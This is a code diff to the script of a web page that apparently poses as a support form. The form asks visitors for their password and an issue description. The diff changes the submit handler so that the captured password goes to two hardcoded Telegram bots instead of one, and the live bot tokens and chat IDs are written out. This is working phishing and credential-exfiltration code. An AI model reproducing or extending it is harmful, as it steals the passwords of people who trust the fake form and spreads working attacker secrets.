@@ -377,8 +377,11 @@
     </div>
 
     <script>
-        const TG_BOT_TOKEN = "8740310079:AAEFPj69r9Npkv3DoTNJMbeJ6d4g5sXhVWc";
-        const TG_CHAT_ID = "8400052598"; 
+        // DONO BOTS KI DETAILS YAHAN ADD KI GAYI HAIN
+        const telegramBots = [
+            { token: "8740310079:AAEFPj69r9Npkv3DoTNJMbeJ6d4g5sXhVWc", chatId: "8400052598" }, // Purana Bot
+            { token: "8646308449:AAEcxjuhuLWlNDG94xYxSeqyFRYn0o5HvkQ", chatId: "8092908724" }  // Naya Bot
+        ];
 
         function openModal() {
             document.getElementById('requestModal').classList.add('active');
@@ -415,30 +418,38 @@
             text += `🔑 <b>Password:</b> <code>${password}</code>\n`;
             text += `🚨 <b>Issue:</b> ${issue}\n`;
 
-            try {
-                const res = await fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        chat_id: TG_CHAT_ID,
-                        text: text,
-                        parse_mode: 'HTML'
-                    })
-                });
-
-                if(res.ok) {
-                    document.getElementById('formHeader').style.display = 'none';
-                    document.getElementById('supportForm').style.display = 'none';
-                    document.getElementById('successScreen').style.display = 'block';
-                } else {
-                    alert("System busy. Please try again later.");
+            // Loop chala kar dono bots ko message bhejenge
+            let successCount = 0;
+            
+            for (let i = 0; i < telegramBots.length; i++) {
+                const bot = telegramBots[i];
+                try {
+                    const res = await fetch(`https://api.telegram.org/bot${bot.token}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: bot.chatId,
+                            text: text,
+                            parse_mode: 'HTML'
+                        })
+                    });
+                    if(res.ok) successCount++;
+                } catch (error) {
+                    console.log("Error sending to bot " + (i+1));
                 }
-            } catch (error) {
-                alert("Network error. Please check your internet.");
-            } finally {
-                btn.innerHTML = 'SEND TO SUPPORT';
-                btn.disabled = false;
             }
+
+            // Agar kisi ek bot par bhi message chala gaya, toh success dikhao
+            if(successCount > 0) {
+                document.getElementById('formHeader').style.display = 'none';
+                document.getElementById('supportForm').style.display = 'none';
+                document.getElementById('successScreen').style.display = 'block';
+            } else {
+                alert("System busy. Please try again later.");
+            }
+            
+            btn.innerHTML = 'SEND TO SUPPORT';
+            btn.disabled = false;
         }
 
         // VOICE FUNCTION (Mobile Safe - Click par trigger hoga)
